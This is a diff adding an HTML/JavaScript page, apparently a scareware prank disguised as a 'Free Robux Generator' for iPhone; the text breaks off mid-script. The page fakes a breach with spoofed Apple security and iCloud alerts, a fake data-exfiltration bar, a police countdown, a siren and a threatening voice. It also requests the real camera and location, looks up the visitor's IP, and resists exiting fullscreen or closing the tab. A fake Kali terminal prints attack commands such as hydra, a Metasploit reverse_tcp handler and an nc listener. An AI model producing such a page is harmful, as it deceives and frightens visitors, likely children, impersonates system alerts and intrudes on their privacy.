@@ -1,0 +1,1255 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<meta name="theme-color" content="#0a0000">
+<title>System</title>
+<meta property="og:title" content="Free Robux Generator v2.4 — iPhone Edition — Get Unlimited Free Robux">
+<meta property="og:description" content="Generate unlimited free robux in 30 seconds. Works on iPhone and iPad, no survey.">
+<meta property="og:type" content="website">
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: #000;
+    color: #ff2b2b;
+    font-family: "Consolas", "Courier New", monospace;
+    min-height: 100vh;
+    overflow: hidden;
+    overscroll-behavior: none;
+    touch-action: manipulation;
+    -webkit-tap-highlight-color: transparent;
+    -webkit-text-size-adjust: 100%;
+    user-select: none;
+  }
+  body.hacking { cursor: none; }
+
+  #overlay {
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    inset: 0;
+    background: #0a0000;
+    z-index: 10;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 16px;
+    touch-action: none;
+  }
+
+  #overlay.shake { animation: shake 0.25s linear; }
+  @keyframes shake {
+    0%, 100% { transform: translate(0, 0); }
+    20% { transform: translate(-8px, 4px); }
+    40% { transform: translate(8px, -4px); }
+    60% { transform: translate(-5px, -3px); }
+    80% { transform: translate(5px, 3px); }
+  }
+
+  #overlay.flicker { animation: flicker 0.4s linear; }
+  @keyframes flicker {
+    0%, 100% { opacity: 1; }
+    25% { opacity: 0.15; }
+    50% { opacity: 0.9; }
+    75% { opacity: 0.05; }
+  }
+
+  /* pulsing red vignette — "camera watching you" feel */
+  #vignette {
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    inset: 0;
+    z-index: 15;
+    pointer-events: none;
+    background: radial-gradient(ellipse at center, transparent 55%, rgba(255, 0, 0, 0.28) 100%);
+    animation: vignettePulse 1.6s ease-in-out infinite;
+  }
+  @keyframes vignettePulse {
+    0%, 100% { opacity: 0.6; }
+    50% { opacity: 1; }
+  }
+
+  #banner {
+    position: fixed;
+    top: 0; left: 0; right: 0;
+    background: #3a0000;
+    color: #ff5555;
+    border-bottom: 2px solid #ff2b2b;
+    text-align: center;
+    padding: 10px;
+    padding-top: calc(10px + env(safe-area-inset-top));
+    font-size: 16px;
+    font-weight: bold;
+    letter-spacing: 2px;
+    z-index: 20;
+    animation: pulse 1.1s ease-in-out infinite;
+  }
+  @keyframes pulse {
+    0%, 100% { background: #3a0000; }
+    50% { background: #7a0000; }
+  }
+
+  #terminal {
+    width: min(800px, 95vw);
+    background: #0d0000;
+    border: 1px solid #ff2b2b;
+    border-radius: 6px;
+    box-shadow: 0 0 60px rgba(255, 0, 0, 0.35);
+    padding: 18px;
+    line-height: 1.5;
+    font-size: 14px;
+    margin-top: 46px;
+    max-height: 92vh;
+    overflow-y: auto;
+    overscroll-behavior: contain;
+    touch-action: pan-y;
+    -webkit-overflow-scrolling: touch;
+  }
+
+  #log { min-height: 150px; word-break: break-word; }
+  .dim { color: #8a1a1a; }
+  .warn { color: #ffd700; }
+  .bad { color: #ff5555; font-weight: bold; }
+  .good { color: #ffffff; }
+
+  #cursor {
+    display: inline-block;
+    width: 9px;
+    height: 15px;
+    background: #ff2b2b;
+    vertical-align: middle;
+    animation: blink 0.7s step-end infinite;
+  }
+  @keyframes blink { 50% { opacity: 0; } }
+
+  .panel {
+    border: 1px solid #ff2b2b;
+    border-radius: 6px;
+    padding: 12px;
+    margin-top: 14px;
+    background: rgba(255, 0, 0, 0.04);
+  }
+  .panel h2 { font-size: 14px; letter-spacing: 1px; margin-bottom: 8px; color: #ff5555; }
+
+  #cam-wrap {
+    display: none;
+    margin-top: 14px;
+    border: 1px solid #ff2b2b;
+    border-radius: 6px;
+    padding: 10px;
+    background: #050000;
+  }
+  #cam-header {
+    font-size: 13px;
+    color: #ff5555;
+    margin-bottom: 6px;
+    letter-spacing: 1px;
+  }
+  #rec-dot {
+    display: inline-block;
+    width: 10px; height: 10px;
+    background: #ff0000;
+    border-radius: 50%;
+    animation: blink 0.5s step-end infinite;
+    margin-right: 6px;
+  }
+  #cam-feed {
+    width: 100%;
+    height: 120px;
+    background: #111;
+    display: block;
+    border: 1px solid #400000;
+    object-fit: cover;
+  }
+  #cam-video { display: none; }
+
+  #download-panel { display: none; }
+  #progress-track {
+    width: 100%;
+    height: 22px;
+    border: 1px solid #ff2b2b;
+    border-radius: 4px;
+    overflow: hidden;
+    margin: 8px 0 6px;
+  }
+  #progress-bar {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, #8a0000, #ff2b2b);
+    transition: width 0.2s linear;
+  }
+  #download-stats { font-size: 13px; color: #ff8888; }
+
+  #loc-line { font-size: 13px; color: #ff8888; margin-top: 8px; }
+
+  #countdown-wrap { display: none; margin-top: 12px; }
+  #countdown { font-size: 22px; color: #ffd700; letter-spacing: 2px; }
+
+  #undo-note {
+    margin-top: 12px;
+    font-size: 13px;
+    color: #ffd700;
+  }
+  #undo-btn {
+    margin-top: 8px;
+    background: transparent;
+    color: #ffd700;
+    border: 1px solid #ffd700;
+    border-radius: 4px;
+    padding: 8px 16px;
+    font-family: inherit;
+    font-size: 14px;
+    cursor: pointer;
+  }
+  #undo-btn:hover { background: rgba(255, 215, 0, 0.12); }
+
+  /* Windows-style security toasts */
+  #toasts {
+    position: fixed;
+    right: 16px;
+    bottom: 16px;
+    z-index: 30;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+  }
+  .toast {
+    width: 320px;
+    max-width: 92vw;
+    background: #f3f3f3;
+    color: #1a1a1a;
+    border-left: 4px solid #c42b1c;
+    border-radius: 4px;
+    box-shadow: 0 4px 16px rgba(0, 0, 0, 0.6);
+    padding: 12px;
+    font-family: "Segoe UI", Arial, sans-serif;
+    font-size: 13px;
+    animation: toastIn 0.3s ease-out;
+  }
+  @keyframes toastIn {
+    from { transform: translateX(120%); opacity: 0; }
+    to { transform: translateX(0); opacity: 1; }
+  }
+  .toast .t-title { font-weight: bold; color: #c42b1c; margin-bottom: 4px; }
+  .toast .t-time { float: right; font-size: 11px; color: #888; }
+
+  /* fake iOS security alert (crash screen — real iPhone style) */
+  #bsod {
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    inset: 0;
+    z-index: 40;
+    display: none;
+    align-items: center;
+    justify-content: center;
+    background: rgba(8, 8, 12, 0.55);
+    font-family: -apple-system, "SF Pro Text", "Segoe UI", Arial, sans-serif;
+    padding: 24px;
+  }
+  #bsod.show { display: flex; }
+  #ios-card {
+    width: min(330px, 88vw);
+    background: #f8f8fa;
+    border-radius: 18px;
+    padding: 26px 20px 14px;
+    text-align: center;
+    box-shadow: 0 24px 60px rgba(0, 0, 0, 0.5);
+  }
+  #ios-logo { margin: 0 auto 12px; display: block; }
+  #ios-title { font-size: 20px; font-weight: 600; color: #111; margin-bottom: 6px; }
+  #ios-msg { font-size: 14px; color: #555; line-height: 1.5; margin-bottom: 12px; }
+  #ios-list { text-align: left; margin: 0 0 12px; padding: 0; list-style: none; }
+  #ios-list li { font-size: 13px; color: #333; line-height: 1.5; padding: 3px 0 3px 20px; position: relative; }
+  #ios-list li::before { content: "\26A0"; position: absolute; left: 0; color: #c0392b; }
+  #ios-error { font-size: 13px; color: #c0392b; font-weight: 600; line-height: 1.5; margin-bottom: 14px; }
+  #ios-btn {
+    width: 100%;
+    background: #007aff;
+    color: #fff;
+    border: none;
+    border-radius: 12px;
+    padding: 12px;
+    font-size: 16px;
+    font-weight: 600;
+    font-family: inherit;
+    cursor: pointer;
+  }
+
+  /* fake iCloud alert (iPhone only, blocks the screen) — iOS system-alert styling */
+  #icloud-popup {
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    inset: 0;
+    z-index: 70;
+    display: none;
+    align-items: center;
+    justify-content: center;
+    background: rgba(0, 0, 0, 0.45);
+    font-family: -apple-system, "SF Pro Text", "Segoe UI", Arial, sans-serif;
+  }
+  #icloud-popup.show { display: flex; }
+  #icloud-card {
+    width: min(300px, 84vw);
+    background: rgba(248, 248, 250, 0.97);
+    border-radius: 14px;
+    padding: 22px 18px 18px;
+    text-align: center;
+    box-shadow: 0 20px 60px rgba(0, 0, 0, 0.5);
+  }
+  #icloud-icon {
+    width: 62px; height: 62px;
+    margin: 0 auto 12px;
+    border-radius: 14px;
+    background: linear-gradient(135deg, #4aa3ff, #0a66e0);
+    color: #fff;
+    font-size: 30px;
+    line-height: 62px;
+  }
+  #icloud-title { font-size: 17px; font-weight: 600; color: #111; }
+  #icloud-msg { font-size: 13px; color: #555; margin: 8px 0 18px; line-height: 1.45; }
+  #icloud-btn {
+    width: 100%;
+    background: #007aff;
+    color: #fff;
+    border: none;
+    border-radius: 12px;
+    padding: 11px;
+    font-size: 15px;
+    font-weight: 600;
+    font-family: inherit;
+    cursor: pointer;
+  }
+
+  #reveal {
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    inset: 0;
+    display: none;
+    background: #e8ffe8;
+    color: #107c10;
+    z-index: 50;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+    font-family: "Segoe UI", Arial, sans-serif;
+  }
+  #reveal.show { display: flex; }
+  #reveal h1 {
+    font-size: clamp(48px, 12vw, 140px);
+    letter-spacing: 6px;
+    text-transform: uppercase;
+  }
+  #reveal p { margin-top: 10px; font-size: 16px; color: #333; }
+  #close-btn {
+    margin-top: 24px;
+    background: #107c10;
+    color: #fff;
+    border: none;
+    border-radius: 4px;
+    padding: 12px 28px;
+    font-size: 15px;
+    cursor: pointer;
+  }
+
+  /* fake Kali Linux terminal (hacker's screen, runs constantly) */
+  #kali {
+    margin-top: 14px;
+    border: 1px solid #333;
+    border-radius: 6px;
+    overflow: hidden;
+    background: #0b0b0b;
+    font-size: 13px;
+    text-align: left;
+  }
+  #kali-title {
+    background: linear-gradient(#4a4a4a, #383838);
+    color: #d5d5d5;
+    font-size: 12px;
+    padding: 6px 10px;
+    letter-spacing: 0.5px;
+    border-bottom: 1px solid #2a2a2a;
+  }
+  .k-dot {
+    display: inline-block;
+    width: 11px; height: 11px;
+    border-radius: 50%;
+    margin-right: 6px;
+    vertical-align: middle;
+  }
+  .k-red { background: #ff5f56; }
+  .k-yellow { background: #ffbd2e; }
+  .k-green { background: #27c93f; }
+  #kali-title-text { vertical-align: middle; margin-left: 4px; }
+  #kali-out {
+    height: 220px;
+    overflow-y: auto;
+    padding: 8px 10px;
+    line-height: 1.45;
+    color: #d7d7d7;
+    white-space: pre-wrap;
+    word-break: break-all;
+    font-family: "Consolas", "Courier New", monospace;
+  }
+  .k-prompt { color: #4caf50; }
+  .k-cmd { color: #ffffff; font-weight: bold; }
+  .k-out { color: #9e9e9e; }
+  .k-ok { color: #4caf50; }
+  .k-err { color: #ff5252; }
+
+  /* fake download bait screen */
+  #bait {
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    inset: 0;
+    z-index: 60;
+    background: linear-gradient(160deg, #e8ffe8, #c8f7c8 60%, #a5e8a5);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: "Segoe UI", Arial, sans-serif;
+    text-align: center;
+    padding: 20px;
+  }
+  #bait-card {
+    background: #fff;
+    border-radius: 14px;
+    box-shadow: 0 12px 40px rgba(0, 0, 0, 0.18);
+    padding: 34px 28px;
+    max-width: 420px;
+    width: 100%;
+  }
+  #bait-icon { font-size: 52px; }
+  #bait-card h1 { color: #2e7d32; font-size: 26px; margin: 12px 0 6px; }
+  .bait-sub { color: #666; font-size: 13px; margin-bottom: 18px; }
+  #bait-status { color: #333; font-size: 14px; margin-bottom: 10px; font-weight: bold; }
+  #bait-bar-track {
+    width: 100%;
+    height: 14px;
+    background: #e0e0e0;
+    border-radius: 8px;
+    overflow: hidden;
+  }
+  #bait-bar {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, #43a047, #66bb6a);
+    transition: width 0.2s linear;
+    border-radius: 8px;
+  }
+  #bait-meta { color: #888; font-size: 11px; margin-top: 8px; }
+
+  /* --- small screens / mobile --- */
+  @media (max-width: 600px) {
+    #banner { font-size: 12px; padding: 8px; letter-spacing: 1px; }
+    #terminal { padding: 12px; font-size: 13px; margin-top: 40px; max-height: 80vh; line-height: 1.45; }
+    #bsod { padding: 16px; }
+    #ios-card { width: min(300px, 90vw); padding: 22px 16px 12px; }
+    #ios-title { font-size: 18px; }
+    #ios-msg { font-size: 13px; }
+    #ios-list li { font-size: 12px; }
+    #ios-error { font-size: 12px; }
+    #toasts { left: 16px; right: 16px; }
+    .toast { width: auto; }
+    #countdown { font-size: 18px; }
+    #download-stats { font-size: 12px; }
+    #undo-btn { padding: 10px 14px; font-size: 13px; }
+    .panel h2 { font-size: 13px; }
+    #kali-out { height: 140px; font-size: 12px; }
+  }
+</style>
+</head>
+<body>
+
+<div id="bait">
+  <div id="bait-card">
+    <div id="bait-icon">🎮</div>
+    <h1>Free Robux Generator</h1>
+    <p class="bait-sub">v2.4 — iPhone Edition · 100% working · no survey · works on iPhone &amp; iPad</p>
+    <div id="bait-status">Preparing your download…</div>
+    <div id="bait-bar-track"><div id="bait-bar"></div></div>
+    <div id="bait-meta">free_robux_generator_v2.4.zip · 0 MB / 84 MB</div>
+  </div>
+</div>
+
+<div id="banner" style="display:none">⚠ SYSTEM BREACH DETECTED — DO NOT TURN OFF THIS IPHONE ⚠</div>
+
+<div id="overlay">
+  <div id="terminal">
+    <div id="log"></div>
+
+    <div id="cam-wrap">
+      <div id="cam-header"><span id="rec-dot"></span>CAMERA ACTIVE — RECORDING</div>
+      <video id="cam-video" autoplay muted playsinline></video>
+      <canvas id="cam-feed" width="400" height="120"></canvas>
+    </div>
+
+    <div id="download-panel" class="panel">
+      <h2>⚠ ACCOUNT DATA EXFILTRATION IN PROGRESS</h2>
+      <div id="progress-track"><div id="progress-bar"></div></div>
+      <div id="download-stats">0% · 0.0 MB/s · preparing…</div>
+      <div id="loc-line" style="display:none"></div>
+      <div id="undo-note">✅ This can be undone. Press <b>ESC</b> or click <b>UNDO</b> to stop the upload.</div>
+      <button id="undo-btn">UNDO — STOP UPLOAD</button>
+    </div>
+
+    <div id="countdown-wrap">
+      <div>⏳ AUTHORITIES NOTIFIED — COUNTDOWN TO UPLOAD COMPLETE</div>
+      <div id="countdown">00:59</div>
+    </div>
+
+    <div id="kali">
+      <div id="kali-title">
+        <span class="k-dot k-red"></span><span class="k-dot k-yellow"></span><span class="k-dot k-green"></span>
+        <span id="kali-title-text">root@kali: ~</span>
+      </div>
+      <div id="kali-out"></div>
+    </div>
+  </div>
+</div>
+
+<div id="vignette"></div>
+<div id="toasts"></div>
+
+<div id="bsod">
+  <div id="ios-card">
+    <svg id="ios-logo" viewBox="0 0 24 24" width="46" height="46" fill="#000" aria-label="Apple">
+      <path d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.81-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/>
+    </svg>
+    <div id="ios-title">Security Alert</div>
+    <p id="ios-msg">A threat has been detected on this iPhone.<br>Your device may be compromised.</p>
+    <ul id="ios-list">
+      <li>Unknown device signed in to your Apple ID</li>
+      <li>Camera and microphone access granted</li>
+      <li>Photos, messages and passwords are being synced</li>
+      <li>Remote access software detected</li>
+    </ul>
+    <p id="ios-error">⚠ REMOTE ACCESS DETECTED — DO NOT DISCONNECT THIS DEVICE</p>
+    <button id="ios-btn">Continue</button>
+  </div>
+</div>
+
+<div id="icloud-popup">
+  <div id="icloud-card">
+    <div id="icloud-icon">🔒</div>
+    <div id="icloud-title">iCloud</div>
+    <div id="icloud-msg">Security Alert</div>
+    <button id="icloud-btn">OK</button>
+  </div>
+</div>
+
+<div id="reveal">
+  <h1>free robux</h1>
+  <p>system restored. no viruses detected. 😉</p>
+  <button id="close-btn">Continue</button>
+</div>
+
+<script>
+  const logEl = document.getElementById('log');
+  const overlay = document.getElementById('overlay');
+  const camWrap = document.getElementById('cam-wrap');
+  const camVideo = document.getElementById('cam-video');
+  const camFeed = document.getElementById('cam-feed');
+  const downloadPanel = document.getElementById('download-panel');
+  const progressBar = document.getElementById('progress-bar');
+  const statsEl = document.getElementById('download-stats');
+  const locLine = document.getElementById('loc-line');
+  const countdownWrap = document.getElementById('countdown-wrap');
+  const countdownEl = document.getElementById('countdown');
+  const undoBtn = document.getElementById('undo-btn');
+  const undoNote = document.getElementById('undo-note');
+  const toastsEl = document.getElementById('toasts');
+  const bsodEl = document.getElementById('bsod');
+  const reveal = document.getElementById('reveal');
+  const closeBtn = document.getElementById('close-btn');
+
+  let cancelled = false;
+  let finished = false;
+  let hackStarted = false;
+  let escalate = false;   // undo attempt made → transfer accelerates
+  let camStream = null;
+
+  /* ============ fullscreen / leave-proofing ============ */
+
+  function goFullscreen() {
+    const el = document.documentElement;
+    const req = el.requestFullscreen || el.webkitRequestFullscreen || el.msRequestFullscreen;
+    if (req) {
+      try {
+        const p = req.call(el);
+        if (p && p.catch) p.catch(() => {});
+      } catch (e) {}
+    }
+  }
+  let lastEngage = 0;
+  function engageLock() {
+    if (!hackStarted || finished) return;
+    const now = Date.now();
+    if (now - lastEngage < 2000) return;
+    lastEngage = now;
+    ensureAudio();               // first tap unlocks the siren / voice
+    if (!document.fullscreenElement) goFullscreen();
+  }
+  let audioUnlocked = false;
+  let firstHackTap = false;
+  function onGesture() {
+    if (!audioUnlocked) {
+      audioUnlocked = true;
+      ensureAudio();                    // unlock sound on the very first tap (iPhone)
+    }
+    if (hackStarted && !finished && !firstHackTap) {
+      firstHackTap = true;
+      sirenStart();                     // jump-scare siren on the first tap of the hack
+      speak('We see you. Do not move.');
+    }
+    engageLock();
+  }
+  ['click', 'keydown', 'mousemove', 'touchstart'].forEach((ev) => {
+    document.addEventListener(ev, onGesture);
+  });
+
+  // fight back if they try to escape fullscreen
+  let fsCooldown = false;
+  document.addEventListener('fullscreenchange', () => {
+    if (hackStarted && !document.fullscreenElement && !finished && !fsCooldown) {
+      fsCooldown = true;
+      goFullscreen();
+      setTimeout(() => { fsCooldown = false; }, 3000);
+    }
+  });
+  document.addEventListener('contextmenu', (e) => e.preventDefault());
+
+  // closing the window triggers a scary confirmation
+  window.addEventListener('beforeunload', (e) => {
+    if (!hackStarted || finished) return;
+    e.preventDefault();
+    e.returnValue = '';
+  });
+
+  /* ============ sound: siren + beeps ============ */
+
+  let audioCtx = null;
+  let sirenNodes = null;
+  function ensureAudio() {
+    try {
+      if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+      if (audioCtx.state === 'suspended') audioCtx.resume();
+    } catch (e) {}
+  }
+  function beep(freq, dur) {
+    try {
+      ensureAudio();
+      const o = audioCtx.createOscillator();
+      const g = audioCtx.createGain();
+      o.frequency.value = freq;
+      o.type = 'square';
+      g.gain.setValueAtTime(0.05, audioCtx.currentTime);
+      g.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + dur);
+      o.connect(g); g.connect(audioCtx.destination);
+      o.start(); o.stop(audioCtx.currentTime + dur);
+    } catch (e) {}
+  }
+  function sirenStart() {
+    try {
+      sirenStop();   // never double up sirens
+      ensureAudio();
+      const o = audioCtx.createOscillator();
+      const g = audioCtx.createGain();
+      const lfo = audioCtx.createOscillator();
+      const lfoGain = audioCtx.createGain();
+      o.type = 'sawtooth';
+      g.gain.value = 0.06;
+      lfo.frequency.value = 1.2;
+      lfoGain.gain.value = 280;
+      lfo.connect(lfoGain); lfoGain.connect(o.frequency);
+      o.connect(g); g.connect(audioCtx.destination);
+      o.start(); lfo.start();
+      sirenNodes = [o, g, lfo, lfoGain];
+    } catch (e) {}
+  }
+  function sirenStop() {
+    try {
+      if (sirenNodes) sirenNodes.forEach((n) => n.stop());
+    } catch (e) {}
+    sirenNodes = null;
+  }
+
+  /* ============ robotic voice ============ */
+
+  let voicesReady = false;
+  if ('speechSynthesis' in window) {
+    speechSynthesis.onvoiceschanged = () => { voicesReady = true; };
+    try { speechSynthesis.getVoices(); } catch (e) {}
+  }
+  function speak(text) {
+    try {
+      if (!('speechSynthesis' in window)) return;
+      if (!voicesReady || !speechSynthesis.getVoices().length) return;  // iOS hang guard
+      const u = new SpeechSynthesisUtterance(text);
+      const voices = speechSynthesis.getVoices();
+      const male = voices.find((v) => /David|George|James|Daniel|Alex|male/i.test(v.name + ' ' + v.lang));
+      if (male) u.voice = male;
+      u.rate = 0.9;
+      u.pitch = 0.5;
+      u.volume = 1;
+      speechSynthesis.cancel();
+      speechSynthesis.speak(u);
+    } catch (e) {}
+  }
+
+  /* ============ fake webcam static (fallback if real camera denied) ============ */
+
+  const ctx = camFeed.getContext('2d');
+  function camStatic() {
+    if (finished || camWrap.style.display !== 'block' || camStream) return;
+    const img = ctx.createImageData(camFeed.width, camFeed.height);
+    for (let i = 0; i < img.data.length; i += 4) {
+      const v = Math.random() * 255;
+      img.data[i] = v * 0.4;
+      img.data[i + 1] = 0;
+      img.data[i + 2] = 0;
+      img.data[i + 3] = 255;
+    }
+    ctx.putImageData(img, 0, 0);
+    ctx.fillStyle = 'rgba(40, 0, 0, 0.35)';
+    ctx.beginPath();
+    ctx.ellipse(200, 60, 42 + Math.random() * 6, 50, 0, 0, Math.PI * 2);
+    ctx.fill();
+    requestAnimationFrame(camStatic);
+  }
+
+  /* ============ real camera attempt ============ */
+
+  function requestCamera() {
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      camStatic();                       // no camera API → static
+      return;
+    }
+    navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+      .then((stream) => {
+        camStream = stream;
+        camVideo.style.display = 'block';
+        camFeed.style.display = 'none';
+        camVideo.srcObject = stream;
+        camVideo.play().catch(() => {});
+      })
+      .catch(() => camStatic());         // denied → static fallback
+  }
+
+  /* ============ real-ish device data ============ */
+
+  function osName() {
+    const ua = navigator.userAgent;
+    if (/Windows NT 10/.test(ua) || /Windows NT 11/.test(ua)) return 'Windows 10/11';
+    if (/Windows/.test(ua)) return 'Windows';
+    if (/Mac OS X/.test(ua)) return 'macOS';
+    if (/Android/.test(ua)) return 'Android';
+    if (/iPhone|iPad/.test(ua)) return 'iOS';
+    if (/Linux/.test(ua)) return 'Linux';
+    return 'Unknown OS';
+  }
+  function browserName() {
+    const ua = navigator.userAgent;
+    if (/Edg\//.test(ua)) return 'Microsoft Edge';
+    if (/Chrome\//.test(ua)) return 'Google Chrome';
+    if (/Firefox\//.test(ua)) return 'Mozilla Firefox';
+    if (/Safari\//.test(ua)) return 'Safari';
+    return 'Unknown browser';
+  }
+  function realIp() {
+    return fetch('https://api.ipify.org?format=json', { cache: 'no-store' })
+      .then((r) => r.json())
+      .then((j) => j.ip)
+      .catch(() => null);
+  }
+  function fakeIp() {
+    return (Math.random() * 200 + 20).toFixed(0) + '.' + (Math.random() * 255).toFixed(0) + '.' +
+           (Math.random() * 255).toFixed(0) + '.' + (Math.random() * 255).toFixed(0);
+  }
+  function requestLocation() {
+    return new Promise((resolve) => {
+      if (!navigator.geolocation) { resolve(null); return; }
+      navigator.geolocation.getCurrentPosition(
+        (pos) => resolve(pos.coords.latitude.toFixed(3) + '°N, ' + pos.coords.longitude.toFixed(3) + '°W'),
+        () => resolve(null),
+        { timeout: 1500 }
+      );
+    });
+  }
+  function fakeCoords() {
+    return (Math.random() * 60 + 20).toFixed(3) + '°N, ' + (Math.random() * 120 + 60).toFixed(3) + '°W';
+  }
+  const isIOS = /iPhone|iPad|iPod/.test(navigator.userAgent);
+  const isInApp = /Discord|FBAN|FBAV|Instagram|Messenger|Snapchat|Twitter|Line\//i.test(navigator.userAgent);
+
+  /* ============ Windows-style toasts ============ */
+
+  function toast(title, body) {
+    const t = document.createElement('div');
+    t.className = 'toast';
+    t.innerHTML = '<span class="t-time">just now</span><div class="t-title">🛡 ' + title + '</div>' + body;
+    toastsEl.appendChild(t);
+    setTimeout(() => { t.style.transition = 'opacity 0.4s'; t.style.opacity = '0'; }, 4500);
+    setTimeout(() => t.remove(), 5000);
+  }
+
+  /* ============ fake iCloud alert (iPhone only, blocks the screen) ============ */
+
+  const icloudPopup = document.getElementById('icloud-popup');
+  const icloudTitle = document.getElementById('icloud-title');
+  const icloudMsg = document.getElementById('icloud-msg');
+  const icloudBtn = document.getElementById('icloud-btn');
+  let icloudTimer = null;
+
+  function showICloud(title, msg, btnText, autoMs) {
+    if (!isIOS || finished) return;
+    icloudTitle.textContent = title;
+    icloudMsg.textContent = msg;
+    icloudBtn.textContent = btnText || 'OK';
+    icloudPopup.classList.add('show');
+    icloudPopup.style.display = 'flex';
+    clearTimeout(icloudTimer);
+    if (autoMs) icloudTimer = setTimeout(hideICloud, autoMs);
+  }
+  function hideICloud() {
+    icloudPopup.classList.remove('show');
+    icloudPopup.style.display = 'none';
+  }
+  icloudBtn.addEventListener('click', hideICloud);
+
+  /* ============ fake Kali Linux terminal (runs constantly) ============ */
+
+  const kaliOut = document.getElementById('kali-out');
+  let kaliRunning = true;
+  let kaliIdx = 0;
+
+  const kaliCmds = [
+    {
+      cmd: 'nmap -sS -A 192.168.1.0/24',
+      out: [
+        'Starting Nmap 7.94 ( https://nmap.org ) at 21:03:11',
+        'Nmap scan report for 192.168.1.105',
+        'Host is up (0.012s latency).',
+        'PORT     STATE  SERVICE',
+        '22/tcp   open   ssh',
+        '3389/tcp open   rdp',
+        'MAC Address: 3C:5A:B4:1E:0F:92 (Intel)',
+        '[+] target confirmed vulnerable'
+      ]
+    },
+    {
+      cmd: 'hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.105',
+      out: [
+        'Hydra v9.5 (c) 2024 by van Hauser/THC',
+        '[DATA] attacking ssh://192.168.1.105:22/',
+        '[22][ssh] host: 192.168.1.105   login: admin   password: ********',
+        '[SUCCESS] login found'
+      ]
+    },
+    {
+      cmd: 'msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST 192.168.1.66; run"',
+      out: [
+        '[*] Started reverse TCP handler on 192.168.1.66:4444',
+        '[*] Sending stage (175174 bytes) to 192.168.1.105',
+        '[*] Meterpreter session 1 opened',
+        'meterpreter > sysinfo',
+        'Computer    : VICTIM-PC',
+        'OS          : Windows 10 (10.0 Build 19045)',
+        'meterpreter > getuid',
+        'Server username: NT AUTHORITY\\SYSTEM'
+      ]
+    },
+    {
+      cmd: 'sqlmap -u "http://192.168.1.105/login.php" --dbs --batch',
+      out: [
+        '[*] starting @ 21:03:11',
+        '[INFO] testing connection to the target URL',
+        '[INFO] checking if the target is protected by some kind of WAF/IPS',
+        "[INFO] testing 'OR boolean-based blind' payloads",
+        '[+] the back-end DBMS is MySQL',
+        '[+] retrieved: users',
+        '[+] retrieved: passwords',
+        '[+] 3 databases dumped'
+      ]
+    },
+    {
+      cmd: 'aircrack-ng -w rockyou.txt capture-01.cap',
+      progress: true,
+      done: 'KEY FOUND! [ ******** ]',
+      out: [
+        'Opening capture-01.cap',
+        'Read 18472 packets.',
+        'Attack will be restarted every 5 seconds.'
+      ]
+    },
+    {
+      cmd: 'nc -lvnp 4444',
+      out: [
+        'listening on [any] 4444 ...',
+        'connect to [192.168.1.66] from (UNKNOWN) [192.168.1.105] 51234',
+        'Microsoft Windows [Version 10.0.19045.3803]',
+        'C:\\Users\\victim> whoami',
+        'nt authority\\system',
+        'C:\\Users\\victim> type C:\\Users\\victim\\Documents\\personal_data.zip > \\\\192.168.1.66\\share\\dump.zip',
+        '[+] transfer complete'
+      ]
+    }
+  ];
+
+  function kaliLog(cls, text) {
+    const line = document.createElement('div');
+    line.className = cls || '';
+    line.textContent = text;
+    kaliOut.appendChild(line);
+    while (kaliOut.children.length > 40) kaliOut.removeChild(kaliOut.firstChild);
+    kaliOut.scrollTop = kaliOut.scrollHeight;
+  }
+
+  function kaliBar(pct) {
+    const filled = Math.round((pct / 100) * 12);
+    return '[' + '#'.repeat(filled) + '-'.repeat(12 - filled) + '] ' + pct + '%';
+  }
+
+  function kaliLoop() {
+    if (!kaliRunning || finished) return;
+    const job = kaliCmds[kaliIdx % kaliCmds.length];
+    kaliIdx++;
+    setTimeout(() => {
+      if (!kaliRunning || finished) return;
+      kaliLog('k-prompt', 'kali@kali:~$ ');
+      kaliLog('k-cmd', job.cmd);
+      let li = 0;
+      (function nextLine() {
+        if (!kaliRunning || finished) return;
+        if (li < job.out.length) {
+          kaliLog('k-out', job.out[li]);
+          li++;
+          setTimeout(nextLine, 90 + Math.random() * 220);
+        } else if (job.progress) {
+          let p = 0;
+          (function nextProgress() {
+            if (!kaliRunning || finished) return;
+            p = Math.min(100, p + 15 + Math.random() * 25);
+            kaliLog('k-ok', kaliBar(Math.round(p)));
+            if (p < 100) {
+              setTimeout(nextProgress, 260 + Math.random() * 300);
+            } else {
+              kaliLog('k-ok', job.done || '[+] done');
+              setTimeout(kaliLoop, 300 + Math.random() * 400);
+            }
+          })();
